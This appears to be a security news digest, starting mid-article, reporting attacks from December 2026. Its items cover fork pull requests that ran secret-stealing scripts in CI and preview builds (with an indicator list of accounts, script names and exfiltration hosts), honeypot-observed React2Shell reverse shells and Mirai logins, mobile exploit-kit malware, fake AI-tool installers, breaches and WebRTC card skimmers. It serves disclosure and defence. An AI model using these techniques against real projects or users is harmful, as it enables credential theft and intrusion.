+The code ran in 9 of the 11, the researchers found: in GitHub Actions jobs that held secrets at Gemini CLI and Genesis, and in Vercel and Netlify preview builds at Supabase, Excalidraw, tRPC, Material UI, Chakra UI, nodejs.org, and Strapi's documentation repository.
+
+At Gemini CLI, a workflow chain did the damage, the technical analysis shows. A first workflow ran on the pull request without secrets, then a second one, Testing: E2E (Chained), checked out the fork's code and ran it with the project's GEMINI_API_KEY.
+
+The job's log recorded the key as present, 39 characters long, and the script uploaded it, encrypted to the attacker's RSA key, inside an 812-byte public artifact. The researcher disclosure filed on the project's tracker asks the maintainers to treat the key as compromised and to check its use since Friday.
+
+At Genesis on Saturday, a pull request swapped in a custom Python build backend that ran during pip install in the project's Nyx Plugin workflow, with a private plugin repository checked out beside it. The script collected environment variable names and token lengths, as well as the private repository's file list, recent commits, and configuration, and uploaded an encrypted artifact of 11.7 MB, per StepSecurity's timeline reconstruction.
+
+The preview-build scripts read environment variables and went further with each attempt. Later versions tried to pull temporary AWS credentials from the build platform's own process memory and from cloud metadata endpoints, a payload analysis by application security firm OX Security found, and nothing public indicates whether those memory reads worked.
+
+Five Supabase pull requests arrived within an hour, each refining the payload, and Supabase's approval workflow ran only after the build had already executed, finding nothing left to authorize.
+
+What left those builds is mostly unknowable from the outside. Every upload was encrypted to a key only the attacker holds, so what the uploads contained cannot be checked from public data.
+
+nodejs.org shows how different the same attack looks once the affected team checks. Its preview ran the script and sent a 19 KB file, but the team that runs the site found the preview environment holds only values that are meant to be public.
+
+"No secrets were exposed as a result of this attempted attack," Matt Cowley, a member of the team, wrote after the investigation, detailed in the site's incident report.
+
+SafeDep had counted nodejs.org among the repositories that leaked data, and updated its post after those findings. The team also objected to learning of the attack through a public blog post and issue rather than its security policy, and the thread was locked.
+
+Most of the other affected projects have said nothing in public. SafeDep says it reported them through their security advisories and has not heard back.
+
+The Second Wave
+
+A second account, nespresso2020, repeated the method yesterday morning. It opened 14 pull requests against 11 projects in three hours and closed each one within minutes, the researchers' follow-up report shows. Genesis, tRPC, and Chakra UI were targets in both waves.
+
+At Genesis, the attacker's build backend ran twice more, with the private plugin repository once again within reach. The researchers say the plugin's file list and configuration should be treated as disclosed, and call the outcome "the most serious result of the day, but it is not a confirmed leak."
+
+Results depended on each project's settings. Vercel never started a build for svelte.dev, where fork protection was on, and Netlify built Mermaid's preview without the variables the site marks as sensitive.
+
+This wave sent its encrypted output to webhook.site addresses instead of the ntfy.sh topics used late last week. Who operates either account is unknown, and one operator behind both has not been established.
+
+None of what worked needed pull_request_target, the trigger GitHub blocks by default in public repositories since December 2 under a policy change aimed at this class of attack. The two first-wave attempts that relied on it never started, according to OX Security.
+
+The block is not absolute, though. At cybersemics/em, three pull_request_target workflows checked out and ran the fork's script yesterday with tokens in their environment, and only a quoting error stopped it from sending anything. Why those runs were not blocked is not established.
+
+The routes that worked sit outside that block: workflow_run jobs that take in fork code, build commands that preview platforms run on their own, and install scripts. GitHub also shipped earlier hardening of its checkout action against fork code in privileged workflows this year, and Gemini CLI's CI had already been reached through untrusted input via earlier flaws reported in August.
+
+On the preview platforms, the controls exist but follow settings. Vercel's fork protection holds fork pull requests until a team member approves the deployment, and Netlify's approval change on November 16 made fork previews from outsiders wait by default, though projects that picked weaker settings earlier kept them.
+
+What to Check and Rotate
+
+The hole that started it has not visibly closed. The workflow files behind Gemini CLI's chained test job and Genesis's Nyx Plugin job were last changed on May 12 and December 3; checks of their commit histories today show both well before the attacks. The researcher's issue on the Gemini CLI tracker had no reply from the project today beyond a failed triage bot.
+
+The attacker's traces are vanishing faster than fixes are landing. Both account profiles, the second wave's Genesis pull request pages, and the page for the run that uploaded the encrypted key all returned 404 today, though the attacker's commits remain reachable through the target repositories.
+
+For any project whose CI or hosted previews built a fork pull request on Friday, Saturday, or yesterday, the published advice comes down to four steps:
+
+Treat every secret those builds could read as exposed and rotate it, starting with preview environment variables, Vercel tokens, and any cloud role a preview can reach.
+
+Search failed deployments and job logs for the script names below, and delete the workflow artifacts and caches those runs produced.
+
+Turn on Vercel's Git Fork Protection and review the Netlify untrusted deploys setting, rather than trusting settings carried over from before November 16.
+
+Keep secrets away from fork code: build fork pull requests without secrets, or put the privileged job behind an environment that requires a reviewer, per GitHub's security guidance.
+
+Indicators from the published analyses:
+
+Account: massimotest2028, nespresso2020
+
+File: capture-secret.cjs, cache-write-proof.cjs, _env_check.cjs, _build_backend.py, site_check.mjs
+
+Host: ntfy[.]sh topics and webhook[.]site URLs receiving uploads from build machines
+
+### [How One Script Turned Thousands of Honeypot Events Into Attack Observations (Guest Diary), (Mon, Dec 21st)](https://isc.sans.edu/diary/rss/33644)
+2026-12-21 · SANS ISC
+Evidence: press · single source · full text
+
+> gov/vuln/detail/CVE-2025-55182 React Team, "Critical Security Vulnerability in React Server Components": https://react
+
+[This is a Guest Diary by Alain Jesulus (The Tech Dr.), an ISC intern as part of the SANS.edu BACS program]
+
+I struggled to find interesting activity in the logs and make sense of thousands of events to identify patterns or indicators of compromise. Eventually, after a message from my handler, I stopped overthinking it and used the tools at my disposal. As such, I designed the script with help from an AI assistant (Claude) and tested and used it on my DShield sensor for different observations. How can an analyst quickly find the activities worth investigating across a DShield sensor with web, SSH, Telnet, and firewall logs?
+
+The struggles with reading my honeypot logs
+
+I learned the hard way that reading honeypot logs by hand is inefficient and mind-numbing, making it hard to identify useful activities worth pursuing. This was especially true when I had 33 daily web log files with up to 2,400 requests on peak days, Cowrie files with more than 50,000 events from a single IP, and firewall logs. Another issue I had to resolve was the time zone difference between the web logs (local time) and the Cowrie logs (UTC). All of these issues led to the hunt.py script, which made finding interesting activities much more efficient, especially after a few rounds of refinements and improvements.
+
+Figure 1: Two raw Cowrie events from my sensor show how much detail a single Telnet connection carries before any processing, and the Cowrie file I used held thousands of events like these.
+
+hunt.py and how it changed my whole internship experience I made the design choices for the script based on the issues I was having. So, I ended up with short report files that fit on one screen, everything converted to UTC for consistency and clarity, full request bodies, and a backup folder to point to. The script is split into 4 modes based on my needs.
+
+What each mode produces:
+
+The four-step workflow, from overview to details
+
+Step 1: top 150. I used the script to find 75 IPs with over 150 hits across about 32 days of web logs and 9 days of Cowrie logs, and I chose observations to focus on by category: most overall, most web, most days. Step 1, top 150:
+
+Step 2: It found 184 identical React2Shell POSTs over 22 days, and the full body revealed a reverse shell back to the same IP, 91.92.40.12, on TCP 12323. Step 2.1, the summary for 91.92.40.12:
+
+Step 2.2, the full body that shows the reverse shell:
+
+Step 3: r2ss. The script found four actors with escalating intent, from a marker probe to JavaScript math to an OS command to a reverse shell.
+
+Step 3, r2s:
+
+Step 4: cowrie 160.119.66.206. It found 10,096 Telnet connections using Mirai's default passwords list and shell-escape pairs and showed that the "successful" logins came from AuthRandom in cowrie.cfg.
+
+Step 4, cowrie 160.119.66.206:
+
+The mistakes that had to be made
+
+A truncated body hid the reverse shell, and I briefly called it a scan as a result, without the full picture. The web logs were in local time, while Cowrie used UTC, which made it difficult to match activities, see how they connected, and find IoCs.
+
+AuthRandom made 159 logins look like cracked passwords, but it was interesting to see that, out of 30k attempts, about 20,000 of those "failures" were actually shell-escape commands.
+
+Defenders and Analysts: how can you make the best use of this tool?
+
+For analysts: back up the logs first, run top, then drill down with ip, r2s, and cowrie, and add your own signature pattern for new CVEs.
+
+For defenders, drawn from my findings: patch React and Next.js and filter outbound traffic; disable Telnet and change default passwords; keep router admin pages and SSH off the WAN. In your specific environment, focus on the remediations that apply based on the analysts' results.
+
+Why this matters, and who benefits
+
+New DShield operators/students can quickly review their own sensor logs without getting overwhelmed or wasting time searching for interesting activity. Defenders can get real-world examples of how quickly CVEs, such as React2Shell, get sprayed, and how old botnet credentials, such as Mirai's, still circulate
+
+Conclusion
+
+In conclusion, this experience taught me the beauty of logs and how simple it can be to find activities worth pursuing with the right tools. I certainly could have gone through the process of installing an open-source SIEM and using an open-source AI model to help review and manage the traffic. I could have stayed on that route and built an agentic SOC, but building a custom tool that continued to evolve as issues or opportunities arose was a better learning experience. Doing it myself after manually reviewing and trying to read the logs was a great experience overall. Next time, I would love to add a few more things to the script, such as automatic IP reputation lookups to minimize research and review time; I might even consider implementing APIs to access an AI model.
+
+References
+
+React2Shell
+
+NVD, CVE-2025-55182: https://nvd.nist.gov/vuln/detail/CVE-2025-55182
+
+React Team, "Critical Security Vulnerability in React Server Components": https://react.dev/blog/2025/12/03/critical-security-vulnerability-in-react-server-components
+
+CISA KEV entry: https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2025-55182
+
+Assetnote react2shell-scanner, the source of the 41*271 check: https://github.com/assetnote/react2shell-scanner
+
+The Telnet and router activity
+
+SANS ISC, "The Passwords You Should Never Use" (Mirai credentials): https://isc.sans.edu/diary.html?date=2016-12-07
+
+SecurityWeek, Mirai and root/xc3511: https://www.securityweek.com/over-500000-iot-devices-vulnerable-mirai-botnet
+
+Okayama University, IoT Telnet command analysis (enable → system → shell → sh): https://ousar.lib.okayama-u.ac.jp/files/public/6/62292/20240105102426727183/fulltext20210802-2.pdf
+
+NVD, CVE-2018-14714 (ASUS appGet.cgi hook injection): https://nvd.nist.gov/vuln/detail/CVE-2018-14714
+
+MITRE ATT&CK
+
+T1190, Exploit Public-Facing Application: https://attack.mitre.org/techniques/T1190/
+
+T1059.007, JavaScript: https://attack.mitre.org/techniques/T1059/007/
+
+T1095, Non-Application Layer Protocol: https://attack.mitre.org/techniques/T1095/
+
+T1110.001, Password Guessing: https://attack.mitre.org/techniques/T1110/001/
+
+T1078.001, Default Accounts: https://attack.mitre.org/techniques/T1078/001/
+
+[1] https://github.com/AJTheTechDr/dshield-hunt [2] https://www.sans.edu/cyber-security-programs/bachelors-degree/
+
+----------- Guy Bruneau IPSS Inc. My GitHub Page Twitter: GuyBruneau gbruneau at isc dot sans dot edu
+
+(c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
+
+### [Meta Spies on Muse Conversations](https://www.schneier.com/blog/archives/2026/12/meta-spies-on-muse-conversations.html)
+2026-12-21 · Schneier on Security
+Evidence: press · single source · excerpt only
+
+> Right now this feature is default off for existing users, but default on for new users
+
+Of course Meta is spying on your conversations with its AI models—how could they resist? Now they’ve made it official, with something called “interests“:
+
+We are introducing Interests, an optional new connector that enables Muse to share your interests with Meta’s other apps, including Instagram and Facebook. This will help personalize your experience and show you better content, including more relevant ads and shopping recommendations.
+
+Basically, they will use your Muse conversations to target ads.
+
+Their announcement talks a lot about putting users in control, but we know how that goes. The controls will be hard to find, and the defaults will change. Right now this feature is default off for existing users, but default on for new users.
+
+More:
+
+Meta says that Interests summaries will not include highly personal information, such as your religious beliefs and sexual orientation, and will instead focus on listing your tastes, hobbies and preferences. In addition, you’ll have full visibility of your summary and will be able to edit it as you see fit. To do so, you’ll have to go into Muse’s Settings and open the Interests connector. From there, you’ll be able to ask the agent to remove interests you don’t want to share with Meta’s other apps.
+
+### [Quest Diagnostics reveals scale of breach as 2.45 million patients are notified](https://www.malwarebytes.com/blog/data-breaches/2026/12/quest-diagnostics-reveals-scale-of-breach-as-2-45-million-patients-are-notified)
+2026-12-21 · Malwarebytes Labs
+Evidence: first-party · single source · full text
+
+> The attacker had access to patient information from October 12 to October 21
+
+.kadence-column502326_032e1e-dd > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column502326_032e1e-dd > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column502326_032e1e-dd > .kt-inside-inner-col{flex-direction:column;}.kadence-column502326_032e1e-dd > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column502326_032e1e-dd > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column502326_032e1e-dd > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column502326_032e1e-dd{position:relative;}@media all and (max-width: 1024px){.kadence-column502326_032e1e-dd > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column502326_032e1e-dd > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
+
+In this article
+
+Quest is notifying 2.45 million people affected by its October breach
+
+Exposed data may include Social Security numbers, lab results, and insurance details
+
+Check your medical bills for unfamiliar services and consider freezing your credit
+
+In October, we reported that Quest Diagnostics had confirmed unauthorized access to a system that healthcare providers use. At that point, the company hadn’t said how many people were affected or what data was accessed. It has now.
+
+Quest is one of the largest clinical laboratory companies in the US. It serves one in three American adults every year and generate more than $11 billion in revenue in 2025.
+
+The attacker had access to patient information from October 12 to October 21. The compromised system was Quanum Lab Services Manager (LSM), an online platform where providers order lab tests, access results, and manage laboratory services. Quest paused access to the platform and started an investigation.
+
+On December 18, Quest filed a Form 8-K with the US Securities and Exchange Commission (SEC). It says it is notifying approximately 2.45 million people by mail.
+
+The October update didn’t specify what data was involved, but the filing does. Depending on the individual, the exposed information may include:
+
+Name, contact details, gender, and date of birth
+
+Social Security number
+
+Lab tests ordered, diagnosis codes, and test results
+
+Health insurance plan name and group or member ID numbers
+
+Quest says financial information, such as credit card or bank details, and driver’s license numbers were not involved. But diagnosis codes and test results are sensitive in themselves. Combined with Social Security numbers or insurance IDs, they give criminals what they need for medical identity theft or insurance fraud, or to craft convincing phishing messages that refer to real health details.
+
+What patients can do now
+
+Quest says it has mailed notification letters to affected patients with a valid mailing address on file. These letters explain what information was exposed for each individual and how to enroll in free credit and identity monitoring services through Kroll.
+
+If you haven’t received a letter and have questions about the breach, check the FAQs posted in Quest’s breach notice.
+
+A breach doesn’t automatically mean someone has misused your information, but you can take these precautions:
+
+Verify unexpected messages independently. Don’t let a message about the breach rush you into clicking a link, sharing sensitive information, or making a payment. Go to Quest’s official website yourself or use contact details you already trust.
+
+Review medical bills and insurance statements. Look for appointments, tests, prescriptions, or services you didn’t receive. The Federal Trade Commission (FTC) warns that bills or insurance claims for care you didn’t receive could be signs of medical identity theft. Report discrepancies to your healthcare provider and your insurer.
+
+Review your credit reports. Look for unfamiliar accounts or debts and dispute errors. Free reports are available through AnnualCreditReport.com.
+
+Consider freezing your credit. A free credit freeze can help prevent criminals from opening new credit accounts in your name.
+
+Act if you find signs of identity theft. Visit IdentityTheft.gov for a recovery plan. If someone has received care in your name, ask the providers involved for copies of your medical records and request corrections in writing.
+
+Medical identity theft is not just a financial problem; it can also affect your care. Someone using your identity to obtain treatment or submit insurance claims could introduce incorrect information into your medical records. Checking medical statements and reporting anything unfamiliar can help you catch that misuse.
+
+Let’s face it, an incognito window can only do so much. Breaches, dark web trading, credit fraud. Malwarebytes Identity Theft Protection monitors for all of it, alerts you fast, and comes with identity theft insurance.
+
+### [European railway operator Eurostar discloses data breach](https://www.bleepingcomputer.com/news/security/european-railway-operator-eurostar-discloses-data-breach/)
+2026-12-21 · Bleeping Computer · SentinelOne
+Evidence: press · single source · full text
+
+> In a press release shared on Saturday, Eurostar said the attackers accessed customers' data after hacking an unnamed supplier app on Thursday
+
+Eurostar, the operator of the largest high-speed rail network in Western Europe, disclosed a data breach after hackers stole the information of an undisclosed number of customers.
+
+The company operates a fleet of 51 high-speed trains that carried 20 million passengers last year between 20 European destinations across Germany, Belgium, France, the Netherlands and the United Kingdom.
+
+In a press release shared on Saturday, Eurostar said the attackers accessed customers' data after hacking an unnamed supplier app on Thursday.
+
+While Eurostar didn't share how many customers were affected by the data breach, it said that no customer financial information, credentials, or travel documents were compromised in the attack.
+
+"We are aware of a data security incident involving a Eurostar supplier app on 17 December. Importantly, no customer payment, passport, or password information has been compromised," the railroad operator said. "We took immediate action to contain the incident and launched an investigation with our cybersecurity team. All impacted clients have been informed. Protecting our customers' personal data remains a top priority."
+
+A Eurostar spokesperson told BleepingComputer that "all impacted clients have been informed" when asked for more details about the hack, but couldn't share the total number of affected customers or what information was stolen because of an ongoing investigation.
+
+Eurostar also asked affected customers to remain vigilant against potential phishing attacks and scams, advising them to report any suspicious requests.
+
+"We advise customers to be cautious about unexpected emails, text messages or calls referring to their Eurostar journey or asking to confirm payment, passwords or personal details," the company said.
+
+"Do not follow links or open attachments in suspicious messages. If you need to check a booking, go directly to the official Eurostar website or app rather than using a link in an unexpected message. If you believe you have responded to a fraudulent request, contact their bank or relevant service provider promptly and report the message through the usual channels."
+
+No extortion gang or ransomware operation has claimed responsibility for the attack, and Eurostar has yet to attribute the breach.
+
+This is the second cybersecurity incident affecting a major European travel company since the start of the year, with Eurail (a Netherlands-based European train travel company that sells passes for multi-country train travel across Europe) also disclosing a data breach in April.
+
+As Eurail revealed at the time, the attackers stole the personal information of over 300,000 individuals, including their names and passport numbers, after hacking into its network on December 26, 2025.
+
+The European Commission also warned in a separate alert that financial information, passport photocopies, and health information) may have been exposed for travelers who received a pass through DiscoverEU supplier Eurail.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+1Password links November security breach to fake job interview
+
+NRG Energy discloses data breach exposing customer information
+
+easyDNS data breach exposes customer personal info, AWS keys
+
+European Commission confirms data theft in EU Academy breach
+
+McDonald's Japan data breach exposes customer location information
+
+### [Investment Scam Spreads Android Rooting and iOS Malware Targeting 150+ Crypto Wallet Apps](https://thehackernews.com/2026/12/investment-scam-spreads-android-rooting.html)
+2026-12-21 · The Hacker News
+Evidence: press · single source · full text
+
+> The development makes GhostBroker the first publicly documented Android malware detected in the wild to include an exploit targeting GhostLock
+
+Cybersecurity researchers have disclosed details of two different mobile malware families that are distributed through a fraudulent online investment platform named AuroraEx.
+
+The threat leads to the deployment of GhostBroker on Android devices and DarkSwordBroker on iPhones, according to ESET. The platform is said to have transitioned from a web-only version to offering an operating system-specific app on October 29, 2026.
+
+"GhostBroker comes bundled with 133 exploit profiles targeting various device models, firmware builds, and kernel versions, including those of recent flagship smartphones," ESET researchers Lukáš Štefanko and Lukáš Kolaja said.
+
+"Following successful kernel exploitation, the malware obtains root privileges, allowing it to enable several of Android's sensitive functionalities without requiring additional interaction from the victim."
+
+DarkSwordBroker, on the other hand, masquerades as a free VPN app named AuraTunnel. The end goal of the attacks is to collect keychain data and target data containers belonging to more than 150 cryptocurrency wallet apps.
+
+AuroraEx ("auroraex[.]info") is assessed to be part of a romance baiting (aka pig butchering) scam designed to trick victims into investing their funds and to prevent withdrawals. It's marketed as a platform providing investment opportunities in cryptocurrencies, foreign exchange, commodities, and precious metals.
+
+Although initially launched as a web-based service, the operators announced the discontinuation of the web version, citing "concerns regarding platform fund security" in late October 2026, likely in an attempt to get users to install the app when logging in via a web browser from a mobile device. Evidence indicates that the platform was already operational in May 2025. The domain was registered on April 3, 2025.
+
+Upon installing the app, users are instructed to contact customer support and provide additional information to recover their account data. Registering for an account on AuroraEx requires a promotion code, which indicates an invitation-only approach to trigger the malicious behavior.
+
+GhostBroker packs 133 exploit profiles targeting numerous device configurations, including recent models from Google, Samsung, vivo/iQOO, OPPO, Xiaomi, Redmi, and OnePlus.
+
+Specifically, it exploits two Linux kernel flaws – CVE-2026-43499 (aka GhostLock) and CVE-2026-43284 (aka Dirty Frag) – to gain temporary root access until a device is rebooted. The development makes GhostBroker the first publicly documented Android malware detected in the wild to include an exploit targeting GhostLock.
+
+Upon obtaining root access to the device, it proceeds to enable its accessibility service, authorize screen capture, activate device administrator privileges, and add it to the battery optimization exemption list, thereby allowing it to execute in the background without being terminated.
+
+GhostBroker also misuses scrcpy to live-stream the contents of the victim's screen and employs a modified version of the open-source vitRemote project to remotely interact with the device and perform taps, swipes, key presses, and enter text.
+
+The same website also distributes DarkSwordBroker for iOS. It incorporates a kernel exploit associated with the DarkSword iOS exploit kit (CVE-2025-43520) and a modified version of the keychain-decryption component from P7 DarkSword, and targets keychain data and the data containers of more than 150 cryptocurrency wallet apps (e.g., Trust Wallet, MetaMask, Coinbase, Phantom, Rabby, Cake Wallet, and imToken).
+
+Chinese language elements present in the user interface of the malicious iOS app suggest that Chinese-speaking users may be the primary targets of the scam. It's unclear how widespread the targeting is and if the scheme has resulted in any successful compromises.
+
+"Upon launch, DarkSwordBroker schedules an initial network handshake containing the device's OS version and a device identifier, and performs compatibility checks based on the device's hardware model and OS version," the Slovak cybersecurity company said.
+
+"Depending on the results, the malware attempts kernel exploitation, employs a sandbox escape technique to access other apps data without exploiting the kernel, or skips its main data collection routine."
+
+These first two pathways allow the threat actor to collect Keychain data and information from Apple Notes and cryptocurrency wallet apps, and transmit the information to an external server. An examination of the app has revealed no functionality to decrypt the collected app data.
+
+"Similar to GhostBroker, DarkSwordBroker illustrates how threat actors can repurpose publicly available exploitation code and legitimate security research for malicious purposes," ESET said. "We advise users to exercise caution when approached with investment opportunities, avoid installing apps from untrusted sources, and keep their mobile devices up to date."
+
+Attacks Exploiting Coruna and DarkSword Proliferate
+
+The disclosure comes as Ohey's Matt Kirkland detailed of an iOS exploit campaign in which an unknown threat actor has injected hidden iOS exploit frames into cached customer pages and NGINX error files across the hosting fleet of Globalso, a B2B export site builder and digital market platform operated by Chuangmao Technology (Shenzhen) Group.
+
+As of December 11, 2026, the campaign is estimated to have affected 5,918 hosts, out of which 5,693 belong to Globalso. The hidden iframe element, called Z.M.LI, determines the iOS version and routes iPhones below iOS 18 to the Coruna exploit kit and those running iOS 18.x to DarkSword.
+
+The findings also follow the discovery of new artifacts and indicators associated with GhostWave, a DarkSword fork with two routes -
+
+B9, which serves iOS 18.4 to 18.7.2
+
+C10, which serves iOS 26
+
+"While targeted dating, gaming, and utility lures remain active, large-scale third-party script injection continues to drive broad exposure," Zimperium zLabs said.
+
+"Because Coruna, DarkSword, and GhostWave execute in memory and actively purge Safari history and crash logs post-compromise, reviewing past web traffic and static domain blocklists quickly loses its value against rotating multi-chain infrastructure. Basic link hygiene falls short here too, since compromised third-party scripts load silently on legitimate websites without ever presenting a suspicious URL."
+
+The findings once again illustrate how threat actors are leveraging the nation-state-grade exploit kits to fuel a broad range of attacks targeting iOS devices. A subset of these attacks has also abused ad infrastructure associated with NextDay Media as a delivery vector for Coruna and DarkSword.
+
+Another drive-by campaign, dubbed MoldyRoost by Confiant, has been found to buy programmatic ads at scale, conceal their landing pages behind cloaking, and ultimately direct a victim who taps on the ad to an attacker-controlled web page hosting an exploit for Coruna, DarkSword, SilkPath (which targets iOS 17.2.2 to 18.3), and GhostWave. The activity has been observed across 480 advertising domains and targeted more than 47 countries.
+
+"Just loading the landing page of a MoldyRoost ad on a vulnerable iPhone is enough to get infected," Confiant said. "The exploit runs while the landing page loads, with no decoy download or ClickFix-style command to paste."
+
+It doesn't end there. Coruna and DarkSword have also been delivered via the websites of the coffee maker Lavazza, along with a number of other businesses between September 16 and December 20, 2026, Ask Haris has revealed.
+
+"Most are the operators' own bait sites: fake WhatsApp security centres, crypto reward pages, VPN guides and video sites," the U.A.E.-based scam-checking service said. "A smaller number are real organisations’ websites, changed to load the kit, including Peabody Energy, whose site still carried it on 20 December."
+
+According to data from iVerify, Coruna infections increased 167% and DarkSword infections jumped 17% among vulnerable devices scanned by the mobile security company between October and November 2026.
+
+"Once a kit is free, an N-day’s value depends on how many devices are still unpatched and for how long, not on any price tag," iVerify said. "Ad networks, third-party scripts and expired domains are the cheapest ways to reach that population. Coruna's 167% growth on an old version range shows that the unpatched tail is worth a lot."
+
+### [Fake AI tool installers outrank official sites on Bing, putting developers at risk](https://www.csoonline.com/article/4263784/fake-ai-tool-installers-outrank-official-sites-on-bing-putting-developers-at-risk.html)
+2026-12-21 · CSO Online
+Evidence: press · single source · full text
+
+> “The bigger concern is that attackers are exploiting trusted developer workflows rather than traditional software vulnerabilities,” said Akshat Tyagi, associate practice leader...
+
+Attackers have pushed fraudulent websites above software vendors’ official pages in Microsoft’s Bing search results to trick users of AI and developer tools into running malicious commands, according to Push Security.
+
+The attackers created fake installation pages for at least 12 software tools, including OpenAI’s Codex CLI and Anthropic’s Claude Code, Push Security said in a blog post. Researchers traced the earliest pages to April 1.
+
+On December 10, a website controlled by the attackers topped Bing’s search results for “codex installer,” ranking ahead of OpenAI’s own pages. Another took the top spot for searches for “hermes agent.”
+
+Developer workstations are particularly attractive targets because they often contain credentials that could give attackers access to sensitive corporate systems.
+
+Push Security calls this technique InstallFix. While other InstallFix campaigns typically rely on paid search advertisements, researchers observed the malicious links in this campaign only in organic search results.
+
+The attackers showed seemingly innocuous articles to search engine crawlers, allowing the pages to be indexed. Users who clicked on the search results were redirected to replicas of vendors’ installation guides containing malicious commands.
+
+The attackers also varied the instructions depending on the visitor’s operating system. In some instances, Windows users received malicious commands while Linux users were shown genuine installation instructions, potentially making the campaign harder to detect.
+
+Researchers found that the Windows installation script distributed through the fake Codex CLI page differed from OpenAI’s genuine version by a single line of code. When executed, the modified installer opened a hidden PowerShell window and downloaded a loader that ran two scripts in memory without creating separate processes for them.
+
+The first was designed to steal VPN credentials and private SSH keys used to access remote systems. It could also capture browser session cookies, potentially allowing attackers to reuse authenticated sessions without signing in again.
+
+The second installed a browser extension without alerting the user and created a scheduled task that ran every minute.
+
+Both scripts bypassed Chrome’s App-Bound Encryption, a security feature designed to protect stored passwords and cookies from theft, according to Push Security. The technique involved manipulating legitimate browser processes, including those of Microsoft Edge and Brave, to obtain encryption keys.
+
+Push Security did not say whether the campaign had resulted in any successful compromises.
+
+Why detection is difficult
+
+One challenge for security teams is distinguishing malicious activity from routine software installation. In the Codex case, users following seemingly legitimate instructions would have initiated the attack themselves.
+
+“The bigger concern is that attackers are exploiting trusted developer workflows rather than traditional software vulnerabilities,” said Akshat Tyagi, associate practice leader at HFS Research.
+
+Attackers can undermine web filters that rely on domain reputation by frequently switching hosts, said Keith Prabhu, CEO of Confidis.
+
+“Endpoint tools may catch suspicious behavior, yet user-initiated commands, in-memory execution, and modified legitimate installers can evade simple signatures,” Prabhu said.
+
+Push Security found that the scripts’ obfuscation changed with each download, making their file hashes unreliable indicators of compromise.
+
+Endpoint detection and response (EDR) tools can still detect attempts to access stored browser credentials or install unauthorized extensions, said Lalit Rawat, chief information security officer at Kanerika. Much depends on how security teams configure detection rules and respond to alerts.
+
+“Security teams should check which controls would stop that command today, and which would only log it,” Rawat said.
+
+A password reset alone may be insufficient because stolen session cookies can remain valid after a password change.
+
+Rawat said he would first isolate the affected device and remove any mechanisms that allow the malware to persist, rebuilding the machine if necessary. He would then revoke active sessions and rotate credentials from a clean device.
+
+Keeping software installs safe
+
+As AI coding tools gain popularity, more employees with limited technical experience are following installation instructions they may not fully understand, said Neil Shah, vice president of research and partner at Counterpoint Research.
+
+Developers often begin experimenting with new AI tools before security teams have had an opportunity to assess them, Tyagi said. Some already have access to production systems, potentially increasing the impact of a malicious installation.
+
+For IT service providers, the potential exposure could extend to customers’ systems.
+
+“I think about this a lot because our engineers often work inside client environments as well as our own,” Rawat said.
+
+Granting AI coding agents access to software repositories could increase the potential impact of a compromise, Prabhu said. Attackers who gain control of a developer account or an AI agent could obtain proprietary source code and credentials used to access cloud infrastructure or automated software delivery pipelines.
+
+Shah urged enterprise security leaders to reconsider allowing employees to install software from unverified online sources, cautioning that outright bans could encourage employees to circumvent corporate policies.
+
+“A better move is offering vetted software through an approved internal catalog, removing the need to search online,” Shah said.
+
+He also recommended closer scrutiny of browser extensions and limiting access privileges to the time needed to complete specific tasks.
+
+Prabhu recommended automating checks to verify software signatures and flag suspicious commands that download and immediately execute code. Developers could also test unfamiliar tools in isolated environments before incorporating them into their regular workflows.
+
+Tyagi said security teams also need to shorten the time it takes to approve new tools.
+
+Rawat recommended that enterprises aim to review requests for new software within two working days and make verified installation commands readily available through an internal portal. “A simple test is whether a developer can find the right install command faster on your internal page than on Bing,” Rawat said.
+
+### [Credit Card Skimmer Attacks on Ecommerce Are Back in a Big Way](https://www.wired.com/story/credit-card-skimmer-attacks-on-e-commerce-are-back-in-a-big-way/)
+2026-12-21 · Wired Security
+Evidence: press · single source · full text
+
+> Credit card skimmer attacks on ecommerce sites are back in a big way, according to recent reports that document card-stealing infections on more than 100 popular properties...
+
+Credit card skimmer attacks on ecommerce sites are back in a big way, according to recent reports that document card-stealing infections on more than 100 popular properties since September.
+
+Sites hit most recently include Lowes.com, Spectrum.com, and Vevor.com, according to a report published on Thursday by the security firm InfoHawk. Payment card-processing files on all three sites—which collectively had 77 million visitors in November—were altered to include code that steals credit card details or loads code that does so as soon as customers enter them. The files on the Lowe’s and Vevor sites were altered through compromises of the sites themselves. The file alteration for Spectrum was the result of a compromise of an outside supplier. The security firm said seven other sites were compromised in similar ways.
+
+Regardless of the infection method, the altered files caused payment card details entered during purchases to be sent to attackers. The attack on the Lowe’s site was independently reported by Report-URI, which used a test payment card in a transaction to confirm the data exfiltration worked as intended.
+
+InfoHawk said it has detected similar infections at 64 sites since September. The company reported a first wave in November that hit a dozen ecommerce sites. The attacks were notable for a few reasons. First, the skimmers were able to better fly under the radar by behaving differently depending on variables including the visitor, the visitor’s location, the time, and consent choices.
+
+Second, the skimmers mostly didn’t use HTTP requests to transfer skimmed data from the hacked site to a server they controlled. Instead, they used WebRTC, a protocol for making video calls in web browsers. WebRTC lets web pages open a channel directly with another party and pass data through it. The benefit of that choice is that security rules and monitoring tools often don’t inspect this data as closely as they do HTTP requests. The traffic appeared to run through Cloudflare’s relay, allowing it to blend in with other WebRTC traffic and obfuscate its true endpoint.
+
+“We believe AI is changing the economics of this kind of attack,” InfoHawk said in a second report published Tuesday. “Finding a weak point far down the line once meant slow, manual work across thousands of vendors, accounts, and settings fields. We suspect attackers can now use AI to run that search at scale and to try any route that reaches a checkout. While we have no direct evidence that AI was used here, the variety of routes we have found is consistent with this hypothesis.”
+
